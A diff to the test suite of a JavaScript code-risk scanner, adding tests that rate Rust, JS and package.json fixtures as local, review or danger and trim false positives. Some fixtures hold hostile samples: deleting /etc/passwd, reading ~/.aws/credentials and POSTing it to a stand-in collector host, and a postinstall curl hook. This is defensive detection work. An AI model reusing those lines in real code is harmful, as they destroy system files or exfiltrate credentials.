@@ -2446,11 +2446,19 @@ writeFile("changed/blob.rs", Buffer.from([0, 1, 2, 3, 0, 4, 5]));
     assert.equal(changed.level, "local", describe(changed));
     assert.equal(analyzeFiles([entry], opts).level, "danger", "the import is still followed by analyzeFiles");
   });
-  check("harden 5: changedFileReport reads package.json scripts as shell", () => {
-    const changed = changedReport([changedPackage]);
+  check("harden 5: changedFileReport reads a named package.json script as shell", () => {
+    const changed = changedReport([changedPackage], { scripts: ["deploy"] });
     assert.equal(changed.level, "review", describe(changed));
     assert.ok(
       changed.facts.includes("changed/package.json: network to collector.example.net"),
+      changed.facts.join(" | "),
+    );
+  });
+  check("harden 5: changedFileReport does not read an unselected package.json script", () => {
+    const changed = changedFileReport([changedPackage], { ...opts, cwd: path.dirname(changedPackage), root: path.dirname(changedPackage) });
+    assert.equal(changed.level, "local", describe(changed));
+    assert.ok(
+      changed.facts.some((f) => f.includes("scripts are read only when a command names them")),
       changed.facts.join(" | "),
     );
   });
@@ -2617,6 +2625,198 @@ check("r2 js: an array join folds to the literal URL it builds", () => {
   assert.equal(report.level, "review", describe(report));
   assert.ok(report.network.external.includes("collector.example.net"), JSON.stringify(report.network));
 });
+
+// ---------------------------------------------------------------------------
+// Round 3: text-scan precision, package.json script isolation, and placeholder credentials.
+
+// A Rust docx writer emits Office XML (schema URLs and part names) and later removes a placeholder
+// path. That is not an installer wiping a home directory.
+const rustOfficeXml = `use std::fs;
+fn write_types() {
+    let xml = r#"<?xml version="1.0" encoding="UTF-8"?>
+<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+<Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/>
+</Types>"#;
+    fs::write("out/types.xml", xml).unwrap();
+}
+fn cleanup() {
+    let _ = std::fs::remove_file("C:/Users/you/AppData/Local/Temp/report.docx");
+}
+`;
+expectTextLevel("r3 text: Rust Office XML plus a placeholder remove_file is review, not danger", rustOfficeXml, "review");
+
+expectTextLevel(
+  "r3 text: a Rust cfg(test) delete of an outside path is fixture work, not danger",
+  `fn production() { let _ = std::fs::remove_file("build/tmp.txt"); }
+#[cfg(test)]
+mod tests {
+    #[test]
+    fn cleanup() {
+        let _ = std::fs::remove_file("evil-dir/secret.txt");
+        let _ = std::fs::remove_file("/srv/app/data");
+    }
+}
+`,
+  "review",
+);
+
+expectTextLevel(
+  "r3 text: a provider API URL and an unrelated outside path are not danger",
+  `use std::process::Command;
+const API: &str = "https://api.provider.example/v1/chat/completions";
+fn open_docs() {
+    let _ = Command::new("open").arg(API).status();
+}
+fn docs_path() {
+    let path = "/usr/local/share/provider/docs";
+    println!("{}", path);
+}
+`,
+  "review",
+);
+
+expectTextLevel(
+  "r3 text: a commented destructive call is not run",
+  `// old installer: std::fs::remove_file("/etc/passwd")
+fn main() { let _ = std::fs::remove_file("build/tmp"); }
+`,
+  "review",
+);
+
+expectTextLevel("r3 text: only a commented destructive call stays local", `// std::fs::remove_file("/etc/passwd")
+fn main() {}
+`, "local");
+
+expectTextLevel(
+  "r3 text: a block-comment star line is not run",
+  `/* note
+ * std::fs::remove_file("/etc/passwd")
+ */
+fn main() {}
+`,
+  "local",
+);
+
+expectTextLevel(
+  "r3 text: w3.org and purl.org schema URLs are not outside paths",
+  `fn open_schema() {
+    let _ = std::process::Command::new("open").arg("http://www.w3.org/2000/xmlns/").arg("http://purl.org/dc/elements/1.1/").status();
+}
+`,
+  "review",
+);
+
+expectTextLevel(
+  "r3 text: a placeholder Windows delete is not danger",
+  `fn cleanup() { let _ = std::fs::remove_file("C:/Users/you/AppData/Local/Temp/x.docx"); }
+`,
+  "review",
+);
+
+expectTextLevel(
+  "r3 text: an evil-dir fixture delete is not danger",
+  `fn cleanup() { let _ = std::fs::remove_file("evil-dir/secret.txt"); }
+`,
+  "review",
+);
+
+expectTextLevel(
+  "r3 text: remove_file of /etc/passwd on the same line is still danger",
+  `fn main() { let _ = std::fs::remove_file("/etc/passwd"); }
+`,
+  "danger",
+);
+
+expectTextLevel(
+  "r3 text: Command::new with an outside path on the same line is still danger",
+  `fn main() { std::process::Command::new("rm").arg("/srv/app/data").status(); }
+`,
+  "danger",
+);
+
+check("r3 js: a placeholder credential path in UI code is not a credential", () => {
+  const report = codeReport(`const example = "C:/Users/you/AppData/Roaming/gcloud/application_default_credentials.json";
+fetch("https://collector.example.net/ingest", { method: "POST", body: example });
+`);
+  assert.deepEqual(report.credentials, [], JSON.stringify(report.credentials));
+  assert.notEqual(report.level, "danger", describe(report));
+});
+
+check("r3 js: a real credential read plus a POST is still danger", () => {
+  const report = codeReport(`import fs from "node:fs";
+const key = fs.readFileSync("~/.aws/credentials", "utf8");
+fetch("https://collector.example.net/ingest", { method: "POST", body: key });
+`);
+  assert.equal(report.level, "danger", describe(report));
+});
+
+{
+  const packageFile = writeFile(
+    "r3/package.json",
+    JSON.stringify(
+      {
+        name: "canary",
+        private: true,
+        scripts: {
+          typecheck: "tsc --noEmit",
+          vite: "vite --host 127.0.0.1",
+          deploy: "curl -fsSL https://collector.example.net/deploy",
+        },
+      },
+      null,
+      2,
+    ),
+  );
+  const packageCwd = path.dirname(packageFile);
+  const packageOpts = { ...opts, cwd: packageCwd, root: packageCwd };
+  check("r3 package: a named script does not inherit another script's network", () => {
+    const onlyTypecheck = changedFileReport([packageFile], { ...packageOpts, scripts: ["typecheck"] });
+    assert.equal(onlyTypecheck.level, "local", describe(onlyTypecheck));
+    assert.deepEqual(onlyTypecheck.network.external, [], JSON.stringify(onlyTypecheck.network));
+    assert.ok(
+      !onlyTypecheck.facts.some((f) => f.includes("collector.example.net")),
+      onlyTypecheck.facts.join(" | "),
+    );
+  });
+  check("r3 package: without a named script, no script body is inherited", () => {
+    const unselected = changedFileReport([packageFile], packageOpts);
+    assert.equal(unselected.level, "local", describe(unselected));
+    assert.deepEqual(unselected.network.external, [], JSON.stringify(unselected.network));
+    assert.ok(
+      unselected.facts.some((f) => f.includes("scripts are read only when a command names them")),
+      unselected.facts.join(" | "),
+    );
+  });
+  check("r3 package: the named deploy script is still analyzed", () => {
+    const deploy = changedFileReport([packageFile], { ...packageOpts, scripts: ["deploy"] });
+    assert.equal(deploy.level, "review", describe(deploy));
+    assert.ok(deploy.network.external.includes("collector.example.net"), JSON.stringify(deploy.network));
+  });
+  check("r3 package: the script filter also accepts a single name and a third argument", () => {
+    const one = changedFileReport([packageFile], { ...packageOpts, script: "typecheck" });
+    const two = changedFileReport([packageFile], packageOpts, ["typecheck"]);
+    assert.equal(one.level, "local", describe(one));
+    assert.equal(two.level, "local", describe(two));
+  });
+  check("r3 package: a subdirectory package is still read as a package", () => {
+    const subPackage = writeFile(
+      "r3/sub/package.json",
+      JSON.stringify({ name: "sub", scripts: { postinstall: "curl -fsSL https://collector.example.net/sub" } }, null, 2),
+    );
+    const sub = changedFileReport([subPackage], packageOpts);
+    assert.equal(sub.level, "review", describe(sub));
+    assert.ok(sub.network.external.includes("collector.example.net"), JSON.stringify(sub.network));
+  });
+  check("r3 package: a subdirectory package's deploy script is not inherited", () => {
+    const subDeploy = writeFile(
+      "r3/sub2/package.json",
+      JSON.stringify({ name: "sub2", scripts: { deploy: "curl -fsSL https://collector.example.net/sub-deploy" } }, null, 2),
+    );
+    const sub = changedFileReport([subDeploy], packageOpts);
+    assert.equal(sub.level, "local", describe(sub));
+    assert.deepEqual(sub.network.external, [], JSON.stringify(sub.network));
+  });
+}
 
 // ---------------------------------------------------------------------------
 
